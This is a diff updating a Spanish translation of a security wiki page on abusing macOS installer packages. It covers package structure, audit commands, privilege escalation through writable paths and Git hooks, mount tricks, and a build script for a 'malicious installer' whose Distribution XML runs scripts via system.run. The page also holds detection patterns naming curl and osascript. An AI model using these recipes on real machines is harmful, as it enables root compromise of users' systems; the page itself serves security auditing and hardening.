@@ -1,24 +1,25 @@
-# Abuso de los instaladores de macOS
+# <span class="translation-source-anchor" id="macos-installers-abuse"></span>Abuso de instaladores de macOS
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Información básica de Pkg
+## <span class="translation-source-anchor" id="pkg-basic-information"></span>Información básica sobre los paquetes
 
-Un **installer package** de macOS (también conocido como archivo `.pkg`) es un formato de archivo utilizado por macOS para **distribuir software**. Estos archivos son como una **caja que contiene todo lo que una pieza de software** necesita para instalarse y ejecutarse correctamente.
+Un **paquete de instalación** de macOS (también conocido como archivo `.pkg`) es un formato de archivo que macOS utiliza para **distribuir software**. Estos archivos son como una **caja que contiene todo lo que necesita un programa** para instalarse y ejecutarse correctamente.
 
-El archivo del paquete es un archivo comprimido que contiene una **jerarquía de archivos y directorios que se instalarán en el equipo** objetivo. También puede incluir **scripts** para realizar tareas antes y después de la instalación, como configurar archivos de configuración o eliminar versiones antiguas del software.
+El archivo del paquete es un archivo comprimido que contiene una **jerarquía de archivos y directorios que se instalarán en el** equipo de destino. También puede incluir **scripts** para realizar tareas antes y después de la instalación, como configurar archivos o eliminar versiones antiguas del software.
 
-### Estructura del paquete
+### <span class="translation-source-anchor" id="package-structure"></span>Estructura del paquete
 
 <figure><img src="../../../images/Pasted Graphic.png" alt="https://www.youtube.com/watch?v=iASSG0_zobQ"><figcaption></figcaption></figure>
 
-- **Distribution (xml)**: Personalizaciones (título, texto de bienvenida…) y comprobaciones de scripts/instalación
+- **Distribution (xml)**: Personalizaciones (título, texto de bienvenida…) y comprobaciones de scripts e instalación
 - **PackageInfo (xml)**: Información, requisitos de instalación, ubicación de instalación y rutas a los scripts que se ejecutarán
-- **Bill of materials (bom)**: Lista de archivos que se instalarán, actualizarán o eliminarán, con sus permisos
-- **Payload (archivo CPIO comprimido con gzip)**: Archivos que se instalarán en `install-location`, indicado en PackageInfo
-- **Scripts (archivo CPIO comprimido con gzip)**: Scripts de preinstalación y postinstalación, además de otros recursos extraídos a un directorio temporal para su ejecución.
+- **Lista de materiales (bom)**: Lista de archivos que se instalarán, actualizarán o eliminarán, con sus permisos
+- **Payload (archivo CPIO comprimido con gzip)**: Archivos que se instalarán en `install-location`, según PackageInfo
+- **Scripts (archivo CPIO comprimido con gzip)**: Scripts previos y posteriores a la instalación y otros recursos, que se extraen en un directorio temporal para ejecutarlos.
 
-### Descomprimir
+### <span class="translation-source-anchor" id="decompress"></span>Descomprimir
+
 ```bash
 # Tool to directly get the files inside a package
 pkgutil --expand "/path/to/package.pkg" "/path/to/out/dir"
@@ -32,11 +33,13 @@ xar -xf "/path/to/package.pkg"
 cat Scripts | gzip -dc | cpio -i
 cpio -i < Scripts
 ```
-Para visualizar el contenido del instalador sin descomprimirlo manualmente, también puedes usar la herramienta gratuita [**Suspicious Package**](https://mothersruin.com/software/SuspiciousPackage/).
 
-### Atajos para el análisis estático
+Para ver el contenido del instalador sin descomprimirlo manualmente, también puedes usar la herramienta gratuita [**Suspicious Package**](https://mothersruin.com/software/SuspiciousPackage/).
 
-Si el objetivo es realizar un análisis, intenta **evitar abrir primero el paquete con `Installer.app`**. Algunos paquetes pueden ejecutar código en cuanto Installer los abre (por ejemplo, mediante `system.run()` o plug-ins del instalador), por lo que la extracción offline suele ser el punto de partida más seguro.
+### <span class="translation-source-anchor" id="static-triage-shortcuts"></span>Accesos directos para el análisis estático
+
+Si el objetivo es analizar el paquete, intenta **no abrirlo primero con `Installer.app`**. Algunos paquetes pueden ejecutar código en cuanto se abren con Installer (por ejemplo, mediante `system.run()` o complementos del instalador), por lo que la extracción sin conexión suele ser el punto de partida más seguro.
+
 ```bash
 PKG="Suspicious.pkg"
 OUT="/tmp/pkg-audit"
@@ -54,65 +57,71 @@ find "$OUT" -type f \( -name Bom -o -name '*.bom' \) -exec lsbom -pf {} \; 2>/de
 xmllint --format "$OUT/Distribution" 2>/dev/null | sed -n '1,200p'
 rg -n 'system\.(run|runOnce)|<script>|launchctl|osascript|curl|chmod 4[0-7]{3}|sudo -u |\$USER|\$HOME|/tmp/|/var/tmp/' "$OUT"
 ```
-## Información básica sobre DMG
 
-Los archivos DMG, o Apple Disk Images, son un formato de archivo utilizado por macOS de Apple para las imágenes de disco. Un archivo DMG es esencialmente una **imagen de disco montable** (contiene su propio sistema de archivos) que contiene datos de bloques sin procesar, normalmente comprimidos y, en ocasiones, cifrados. Cuando abres un archivo DMG, macOS lo **monta como si fuera un disco físico**, lo que permite acceder a su contenido.
+## <span class="translation-source-anchor" id="dmg-basic-information"></span>Información básica sobre los DMG
+
+Los archivos DMG, o imágenes de disco de Apple, son un formato de archivo que macOS de Apple utiliza para las imágenes de disco. Un archivo DMG es, en esencia, una **imagen de disco que se puede montar** (contiene su propio sistema de archivos) y que contiene datos en bloques sin procesar, normalmente comprimidos y, a veces, cifrados. Cuando abres un archivo DMG, macOS **lo monta como si fuera un disco físico**, lo que te permite acceder a su contenido.
 
 > [!CAUTION]
-> Ten en cuenta que los instaladores **`.dmg`** admiten **tantos formatos** que, en el pasado, algunos que contenían vulnerabilidades fueron abusados para obtener **ejecución de código en el kernel**.
+> Ten en cuenta que los instaladores **`.dmg`** admiten **tantos formatos** que, en el pasado, algunos de ellos con vulnerabilidades se aprovecharon para obtener **ejecución de código en el kernel**.
 
-### Estructura de una imagen de disco
+### <span class="translation-source-anchor" id="disk-image-structure"></span>Estructura de una imagen de disco
 
 <figure><img src="../../../images/image (225).png" alt=""><figcaption></figcaption></figure>
 
-La jerarquía de un archivo DMG puede variar según su contenido. Sin embargo, para los DMG de aplicaciones, normalmente sigue esta estructura:
+La jerarquía de un archivo DMG puede variar según el contenido. Sin embargo, en el caso de las imágenes DMG de aplicaciones, suele tener esta estructura:
 
-- Nivel superior: Es la raíz de la imagen de disco. A menudo contiene la aplicación y posiblemente un enlace a la carpeta Applications.
-- Aplicación (.app): Es la aplicación real. En macOS, una aplicación suele ser un paquete que contiene muchos archivos y carpetas individuales que conforman la aplicación.
-- Enlace a Applications: Es un acceso directo a la carpeta Applications en macOS. Su propósito es facilitar la instalación de la aplicación. Puedes arrastrar el archivo .app a este acceso directo para instalar la aplicación.
+- Nivel superior: es la raíz de la imagen de disco. A menudo contiene la aplicación y, posiblemente, un enlace a la carpeta Aplicaciones.
+  - Aplicación (.app): es la aplicación propiamente dicha. En macOS, una aplicación suele ser un paquete que contiene muchos archivos y carpetas individuales que la componen.
+  - Enlace a Aplicaciones: es un acceso directo a la carpeta Aplicaciones de macOS. Su propósito es facilitar la instalación de la aplicación. Puedes arrastrar el archivo .app hasta este acceso directo para instalarla.
 
-## Privesc mediante abuso de pkg
+## <span class="translation-source-anchor" id="privesc-via-pkg-abuse"></span>Escalada de privilegios mediante abuso de paquetes
 
-### Ejecución desde directorios públicos
+### <span class="translation-source-anchor" id="execution-from-public-directories"></span>Ejecución desde directorios públicos
 
-Si un script de preinstalación o postinstalación ejecuta un archivo como **`/var/tmp/Installerutil`** y un atacante puede reemplazar ese archivo, podrá escalar privilegios cuando el instalador lo invoque. Las charlas y el walkthrough citados muestran variantes de este patrón inseguro de scripts externos.<sup>[[1]](#references)</sup><sup>[[3]](#references)</sup><sup>[[4]](#references)</sup>
+Si un script de preinstalación o posinstalación ejecuta un archivo como **`/var/tmp/Installerutil`** y un atacante puede reemplazar ese archivo, podrá escalar privilegios cuando el instalador lo invoque. Las charlas y demostraciones citadas muestran variantes de este patrón inseguro de scripts externos.<sup>[[1]](#references)</sup><sup>[[3]](#references)</sup><sup>[[4]](#references)</sup>
 
 <figure><img src="../../../images/Pasted Graphic 5.png" alt="https://www.youtube.com/watch?v=iASSG0_zobQ"><figcaption><p><a href="https://www.youtube.com/watch?v=kCXhIYtODBg">https://www.youtube.com/watch?v=kCXhIYtODBg</a></p></figcaption></figure>
 
 ### AuthorizationExecuteWithPrivileges
 
-Esta es una [función pública](https://developer.apple.com/documentation/security/1540038-authorizationexecutewithprivileg) que varios instaladores y updaters invocan para **ejecutar algo como root**. Esta función acepta como parámetro la **ruta** del **archivo** que se debe **ejecutar**; sin embargo, si un atacante pudiera **modificar** este archivo, podría **abusar** de su ejecución con root para **escalar privilegios**.
+Esta es una [función pública](https://developer.apple.com/documentation/security/1540038-authorizationexecutewithprivileg) a la que llaman varios instaladores y actualizadores para **ejecutar algo como root**. Esta función acepta como parámetro la **ruta** del **archivo** que se debe **ejecutar** ; sin embargo, si un atacante pudiera **modificar** este archivo, podría **abusar** de su ejecución con privilegios de root para **escalar privilegios**.
+
 ```bash
 # Breakpoint in the function to check which file is loaded
 (lldb) b AuthorizationExecuteWithPrivileges
 # You could also check FS events to find this misconfig
 ```
+
 Para obtener más información, consulta esta charla: [https://www.youtube.com/watch?v=lTOItyjTTkw](https://www.youtube.com/watch?v=lTOItyjTTkw)<sup>[[8]](#references)</sup>
 
-### Abuso del entorno y del shebang
+### <span class="translation-source-anchor" id="environment-and-shebang-abuse"></span>Abuso del entorno y del shebang
 
-Los bugs modernos de PackageKit demostraron que los scripts de instalación suelen ejecutarse como **código root de confianza**, aunque sigan manteniendo cerca un contexto controlado por el atacante. Al auditar paquetes de proveedores, presta especial atención a:
+Los errores modernos de PackageKit demostraron que los scripts del instalador suelen ejecutarse como **código de root confiable** mientras mantienen cerca un contexto controlado por el atacante. Al auditar paquetes de proveedores, presta especial atención a lo siguiente:
 
 - Intérpretes de shell como `#!/bin/zsh` / `#!/bin/bash`
-- Llamadas como `sudo -u $USER`, `launchctl asuser`, o cualquier lógica que confíe en `$USER`, `$HOME`, `PATH`, `TMPDIR` o rutas relativas
-- Intérpretes que no sean de shell y que puedan cargar archivos de inicialización o libraries controlados por el usuario
+- Llamadas como `sudo -u $USER`, `launchctl asuser` o cualquier lógica que confíe en `$USER`, `$HOME`, `PATH`, `TMPDIR` o rutas relativas
+- Intérpretes que no son de shell y que pueden cargar archivos de inicio o bibliotecas controlados por el usuario
+
 ```bash
 pkgutil --expand-full Target.pkg /tmp/target-pkg
 find /tmp/target-pkg -type f \( -name preinstall -o -name postinstall \) -exec sh -c 'printf "\n### %s\n" "$1"; head -n 1 "$1"' sh {} \;
 rg -n '^#!/bin/(zsh|bash)|sudo -u |launchctl asuser|\$USER|\$HOME|PATH=|/usr/bin/env ' /tmp/target-pkg
 ```
-Para el bug de entorno root de PackageKit de 2024 (herencia de `~/.zshenv` / `~/.bash*` durante instalaciones iniciadas por el usuario), consulta [la página genérica sobre macOS privesc](../macos-privilege-escalation.md). Si el paquete está **firmado por Apple**, el mismo bug del script puede volverse **relevante para SIP/TCC** porque `system_installd` puede tener `com.apple.rootless.install.heritable`; consulta [la página sobre SIP](../macos-security-protections/macos-sip.md).<sup>[[5]](#references)</sup><sup>[[6]](#references)</sup>
 
-### Entradas con estado y callbacks implícitos
+Para el error de entorno de root de PackageKit de 2024 (herencia de `~/.zshenv` / `~/.bash*` durante instalaciones iniciadas por el usuario), consulta [la página genérica sobre escalada de privilegios en macOS](../macos-privilege-escalation.md). Si el paquete está **firmado por Apple**, el mismo error en el script puede ser **relevante para SIP/TCC** porque `system_installd` puede llevar `com.apple.rootless.install.heritable`; consulta [la página de SIP](../macos-security-protections/macos-sip.md).<sup>[[5]](#references)</sup><sup>[[6]](#references)</sup>
 
-No limites la revisión a la command injection obvia. Un `preinstall`/`postinstall` root puede cruzar un límite de confianza cuando consume **estado que existía antes de la instalación**: archivos predecibles en `/tmp` o `/var/tmp`, un árbol de instalación existente con permisos de escritura para el usuario, archivos de configuración, metadatos del repositorio o un nombre de usuario que posteriormente se pasa a `chown`.<sup>[[9]](#references)[[10]](#references)</sup>
+### <span class="translation-source-anchor" id="stateful-inputs-and-implicit-callbacks"></span>Entradas con estado y devoluciones de llamada implícitas
 
-Dos fallos recientes de instaladores de Homebrew ilustran variantes reutilizables:
+No limites la revisión a la inyección de comandos evidente. Un `preinstall`/`postinstall` ejecutado como root puede cruzar un límite de confianza cuando consume **estado existente antes de la instalación**: archivos previsibles en `/tmp` o `/var/tmp`, un árbol de instalación existente con permisos de escritura para el usuario, archivos de configuración, metadatos del repositorio o un nombre de usuario que luego se pasa a `chown`.<sup>[[9]](#references)[[10]](#references)</sup>
 
-- **Ownership seleccionado por el atacante:** un override del usuario del paquete se leía desde `/var/tmp/.homebrew_pkg_user.plist`, que era predecible, sin validar su propietario, modo, ACLs, estado de symlink ni procedencia. Un usuario con pocos privilegios podía seleccionar su propia cuenta y un `postinstall` root posterior transfería recursivamente el ownership del árbol y la cache de Homebrew a esa cuenta. Esto era un fallo de asignación de privilegios, no shell injection.<sup>[[9]](#references)</sup>
-- **Callbacks de herramientas desde un árbol existente:** un `postinstall` root ejecutaba `git checkout` dentro de una instalación que intencionadamente permitía escritura a su usuario habitual. Por tanto, colocar un `.git/hooks/post-checkout` ejecutable convertía una actualización posterior del paquete mediante GUI/MDM en ejecución de código como root. En la ruta de Intel, combinar el directorio `.git` incluido en el paquete con el repositorio existente también conservaba los hooks añadidos por el atacante.<sup>[[10]](#references)</sup>
+Dos fallos recientes del instalador de Homebrew ilustran variantes reutilizables:
 
-La segunda primitiva es fácil de modelar durante un test autorizado; el trigger solo ocurre cuando el instalador privilegiado vulnerable ejecuta posteriormente una operación de Git capaz de activar hooks.<sup>[[10]](#references)</sup>
+- **Propiedad elegida por el atacante:** se leía una anulación del usuario del paquete desde el archivo previsible `/var/tmp/.homebrew_pkg_user.plist` sin validar su propietario, modo, ACL, estado de los enlaces simbólicos ni procedencia. Un usuario con pocos privilegios podía elegir su propia cuenta y, posteriormente, un `postinstall` ejecutado como root transfería recursivamente a esa cuenta la propiedad del árbol y la caché de Homebrew. Esto era un fallo de asignación de privilegios, no una inyección de shell.<sup>[[9]](#references)</sup>
+- **Devoluciones de llamada de herramientas desde un árbol existente:** un `postinstall` ejecutado como root ejecutó `git checkout` dentro de una instalación que su usuario habitual podía modificar intencionadamente. Por tanto, colocar un ejecutable en `.git/hooks/post-checkout` convirtió una posterior actualización del paquete mediante GUI/MDM en una ejecución de código como root. En la ruta de Intel, combinar el directorio `.git` del paquete con el repositorio existente también conservaba los hooks añadidos por el atacante.<sup>[[10]](#references)</sup>
+
+La segunda primitiva es fácil de modelar durante una prueba autorizada; el desencadenador solo se activa cuando el instalador privilegiado vulnerable ejecuta posteriormente una operación de Git que admite hooks.<sup>[[10]](#references)</sup>
+
 ```bash
 repo=/path/to/user-writable/install
 mkdir -p "$repo/.git/hooks"
@@ -123,7 +132,9 @@ EOF
 chmod +x "$repo/.git/hooks/post-checkout"
 # Wait for the privileged .pkg install/upgrade; do not invoke it as root just to test.
 ```
-Expande los paquetes anidados y asigna cada fuente controlada por el atacante a un sink privilegiado. Además de la ejecución directa, busca parsers, cambios de propiedad y herramientas con mecanismos de plug-in/hook.<sup>[[9]](#references)[[10]](#references)</sup>
+
+Descomprime los paquetes anidados y rastrea cada origen controlado por el atacante hasta un destino privilegiado. Además de la ejecución directa, busca analizadores, cambios de propietario y herramientas con mecanismos de complementos/hooks.<sup>[[9]](#references)[[10]](#references)</sup>
+
 ```bash
 PKG=Target.pkg
 OUT=$(mktemp -d)
@@ -132,34 +143,38 @@ grep -RniE '(/var/tmp|/tmp|defaults[[:space:]]+read|PlistBuddy|chown[[:space:]]+
 grep -RniE '(^|[;&|[:space:]])(git|svn|hg|npm|pip|ruby|python)[[:space:]]' "$OUT"
 grep -RniE '(checkout|reset|submodule|hooksPath|GIT_(DIR|CONFIG)|PYTHONPATH|RUBYOPT)' "$OUT"
 ```
-Para hardening, mueve los inputs privilegiados a un directorio de staging propiedad de root y valida cada path inmediatamente antes de usarlo (archivo normal, propietario/modo esperados, sin ACL inseguras y sin recorrido mediante symlinks). Evita cambiar recursivamente la propiedad desde una identidad no confiable. Cuando Git deba ejecutarse sobre un árbol preexistente, suprime explícitamente los callbacks (por ejemplo, `git -c core.hooksPath=/dev/null ...`) o reemplaza atómicamente los metadatos del repositorio antes de invocar Git.<sup>[[9]](#references)[[10]](#references)</sup>
 
-### Ejecución mediante montaje
+Para reforzar la seguridad, mueve las entradas privilegiadas a un directorio de preparación propiedad de root y valida cada ruta inmediatamente antes de usarla (archivo normal, propietario y modo esperados, sin ACL inseguras ni seguimiento de enlaces simbólicos). Evita cambiar recursivamente la propiedad desde una identidad que no sea de confianza. Cuando Git deba ejecutarse sobre un árbol preexistente, desactiva explícitamente las devoluciones de llamada (por ejemplo, `git -c core.hooksPath=/dev/null ...`) o sustituye atómicamente los metadatos del repositorio antes de invocar Git.<sup>[[9]](#references)[[10]](#references)</sup>
 
-Si un installer escribe en `/tmp/fixedname/bla/bla`, es posible **crear un montaje** sobre `/tmp/fixedname` con noowners para poder **modificar cualquier archivo durante la instalación** y abusar del proceso de instalación.
+### <span class="translation-source-anchor" id="execution-by-mounting"></span>Ejecución mediante montaje
 
-Un ejemplo de esto es **CVE-2021-26089**, que logró **sobrescribir un script periódico** para obtener ejecución como root. Para obtener más información, consulta la charla: [**OBTS v4.0: "Mount(ain) of Bugs" - Csaba Fitzl**](https://www.youtube.com/watch?v=jSYPazD4VcE)<sup>[[7]](#references)</sup>
+Si un instalador escribe en `/tmp/fixedname/bla/bla`, es posible **crear un montaje** sobre `/tmp/fixedname` con la opción noowners para poder **modificar cualquier archivo durante la instalación** y abusar del proceso de instalación.
 
-## pkg como malware
+Un ejemplo de esto es **CVE-2021-26089** , que permitió **sobrescribir un script periódico** para obtener ejecución como root. Para más información, consulta la charla: [**OBTS v4.0: «Mount(ain) of Bugs» - Csaba Fitzl**](https://www.youtube.com/watch?v=jSYPazD4VcE)<sup>[[7]](#references)</sup>
 
-### Payload vacío
+## <span class="translation-source-anchor" id="pkg-as-malware"></span>pkg como malware
 
-Es posible simplemente generar un archivo **`.pkg`** con **scripts pre y post-install** sin ningún payload real aparte del malware incluido en los scripts.<sup>[[2]](#references)</sup>
+### <span class="translation-source-anchor" id="empty-payload"></span>Carga útil vacía
 
-### JS en Distribution xml
+Es posible generar simplemente un archivo **`.pkg`** con **scripts previos y posteriores a la instalación** , sin ninguna carga útil real aparte del malware contenido en los scripts.<sup>[[2]](#references)</sup>
 
-Es posible añadir etiquetas **`<script>`** en el archivo **distribution xml** del paquete; ese código se ejecutará y podrá **ejecutar comandos** mediante **`system.run`**:
+### <span class="translation-source-anchor" id="js-in-distribution-xml"></span>JavaScript en el XML de Distribution
+
+Es posible añadir etiquetas **`<script>`** al archivo **XML de Distribution** del paquete; ese código se ejecutará y podrá **ejecutar comandos** mediante **`system.run`**:
 
 <figure><img src="../../../images/image (1043).png" alt=""><figcaption></figcaption></figure>
 
-En los paquetes de distribución, esto suele depender de que el archivo `Distribution` de nivel superior habilite scripts externos, por ejemplo mediante `allow-external-scripts="true"`. Por lo tanto, revisar únicamente `preinstall` / `postinstall` no es suficiente: el **Distribution XML** en sí puede contener hooks `installation-check` / `volume-check` y rutas de ejecución directas mediante `system.run()` / `system.runOnce()`.
+En los paquetes de distribución, esto suele depender de que el archivo `Distribution` de nivel superior habilite scripts externos, por ejemplo, con `allow-external-scripts="true"`. Por tanto, revisar solo `preinstall` / `postinstall` no es suficiente: el **propio XML de Distribution** puede contener hooks `installation-check` / `volume-check` y rutas de ejecución directa mediante `system.run()` / `system.runOnce()`.
+
 ```bash
 xmllint --format Distribution | sed -n '1,200p'
 rg -n 'allow-external-scripts|system\.(run|runOnce)|installation-check|volume-check|function ' Distribution
 ```
-### Instalador con backdoor
 
-Instalador malicioso que utiliza un script y código JS dentro de dist.xml
+### <span class="translation-source-anchor" id="backdoored-installer"></span>Instalador con puerta trasera
+
+Instalador malicioso que usa un script y código JavaScript dentro de dist.xml
+
 ```bash
 # Package structure
 mkdir -p pkgroot/root/Applications/MyApp
@@ -182,54 +197,57 @@ pkgbuild --root pkgroot/root --scripts pkgroot/scripts --identifier com.maliciou
 cat > ./dist.xml <<EOF
 <?xml version="1.0" encoding="utf-8"?>
 <installer-gui-script minSpecVersion="1">
-<title>Malicious Installer</title>
-<options allow-external-scripts="true" customize="allow" require-scripts="true"/>
-<script>
-<![CDATA[
-function installationCheck() {
-if (system.isSandboxed()) {
-my.result.title = "Cannot install in a sandbox.";
-my.result.message = "Please run this installer outside of a sandbox.";
-return false;
-}
-return true;
-}
-function volumeCheck() {
-return true;
-}
-function preflight() {
-system.run("/path/to/preinstall");
-}
-function postflight() {
-system.run("/path/to/postinstall");
-}
-]]>
-</script>
-<choices-outline>
-<line choice="default">
-<line choice="myapp"/>
-</line>
-</choices-outline>
-<choice id="myapp" title="MyApp">
-<pkg-ref id="com.malicious.myapp"/>
-</choice>
-<pkg-ref id="com.malicious.myapp" installKBytes="0" auth="root">#myapp.pkg</pkg-ref>
+    <title>Malicious Installer</title>
+    <options allow-external-scripts="true" customize="allow" require-scripts="true"/>
+    <script>
+        <![CDATA[
+        function installationCheck() {
+            if (system.isSandboxed()) {
+                my.result.title = "Cannot install in a sandbox.";
+                my.result.message = "Please run this installer outside of a sandbox.";
+                return false;
+            }
+            return true;
+        }
+        function volumeCheck() {
+            return true;
+        }
+        function preflight() {
+            system.run("/path/to/preinstall");
+        }
+        function postflight() {
+            system.run("/path/to/postinstall");
+        }
+        ]]>
+    </script>
+    <choices-outline>
+        <line choice="default">
+            <line choice="myapp"/>
+        </line>
+    </choices-outline>
+    <choice id="myapp" title="MyApp">
+        <pkg-ref id="com.malicious.myapp"/>
+    </choice>
+    <pkg-ref id="com.malicious.myapp" installKBytes="0" auth="root">#myapp.pkg</pkg-ref>
 </installer-gui-script>
 EOF
 
 # Build final
 productbuild --distribution dist.xml --package-path myapp.pkg final-installer.pkg
 ```
+
+
+
 ## <span class="translation-source-anchor" id="references"></span>Referencias
 
-- [1] [DEF CON 27 - Desempaquetando PKGs: Una mirada al interior de los paquetes de instalación de macOS y fallos de seguridad comunes](https://www.youtube.com/watch?v=iASSG0_zobQ)
-- [2] [OBTS v4.0: "El mundo salvaje de los instaladores de macOS" - Tony Lambert](https://www.youtube.com/watch?v=Eow5uNHtmIg)
-- [3] [DEF CON 27 - Desempaquetando PKGs: Una mirada al interior de los paquetes de instalación de macOS](https://www.youtube.com/watch?v=kCXhIYtODBg)
-- [4] [RedTeamRecipe - Red Teaming en macOS: Explotando paquetes de instalación](https://redteamrecipe.com/macos-red-teaming?utm_source=pocket_shared#heading-exploiting-installer-packages)
-- [5] [CVE-2024-27822: Escalada de privilegios en PackageKit de macOS](https://khronokernel.com/macos/2024/06/03/CVE-2024-27822.html)
-- [6] [Rompiendo SIP con paquetes firmados por Apple](https://www.l3harris.com/newsroom/editorial/2024/03/breaking-sip-apple-signed-packages)
-- [7] [OBTS v4.0: "Montaña de bugs" - Csaba Fitzl](https://www.youtube.com/watch?v=jSYPazD4VcE)
-- [8] [DEF CON 25 - Patrick Wardle - Muerte por 1000 instaladores en macOS y todo está roto](https://www.youtube.com/watch?v=lTOItyjTTkw)
-- [9] [El instalador de Homebrew para macOS confía en un plist package-user controlado por el usuario](https://github.com/Homebrew/brew/security/advisories/GHSA-59v8-x8q4-px5c)
-- [10] [Ejecución de código como root mediante Git hooks en un postinstall PKG de macOS](https://github.com/Homebrew/brew/security/advisories/GHSA-6689-q779-c33m)
+- [1] [DEF CON 27 - Desempaquetando paquetes: una mirada al interior de los paquetes del instalador de macOS y a fallos de seguridad comunes](https://www.youtube.com/watch?v=iASSG0_zobQ)
+- [2] [OBTS v4.0: «El salvaje mundo de los instaladores de macOS» - Tony Lambert](https://www.youtube.com/watch?v=Eow5uNHtmIg)
+- [3] [DEF CON 27 - Desempaquetando paquetes: una mirada al interior de los paquetes del instalador de macOS](https://www.youtube.com/watch?v=kCXhIYtODBg)
+- [4] [RedTeamRecipe: pruebas de Red Team en macOS: explotación de paquetes de instalación](https://redteamrecipe.com/macos-red-teaming?utm_source=pocket_shared#heading-exploiting-installer-packages)
+- [5] [CVE-2024-27822: escalada de privilegios en PackageKit de macOS](https://khronokernel.com/macos/2024/06/03/CVE-2024-27822.html)
+- [6] [Romper SIP con paquetes firmados por Apple](https://www.l3harris.com/newsroom/editorial/2024/03/breaking-sip-apple-signed-packages)
+- [7] [OBTS v4.0: «Montaña de errores» - Csaba Fitzl](https://www.youtube.com/watch?v=jSYPazD4VcE)
+- [8] [DEF CON 25 - Patrick Wardle - Muerte por mil instaladores en macOS: todo está roto!](https://www.youtube.com/watch?v=lTOItyjTTkw)
+- [9] [El instalador de Homebrew para macOS confía en un archivo plist package-user controlado por el usuario](https://github.com/Homebrew/brew/security/advisories/GHSA-59v8-x8q4-px5c)
+- [10] [Ejecución de código como root mediante hooks de Git en un script postinstall de un PKG de macOS](https://github.com/Homebrew/brew/security/advisories/GHSA-6689-q779-c33m)
 {{#include ../../../banners/hacktricks-training.md}}
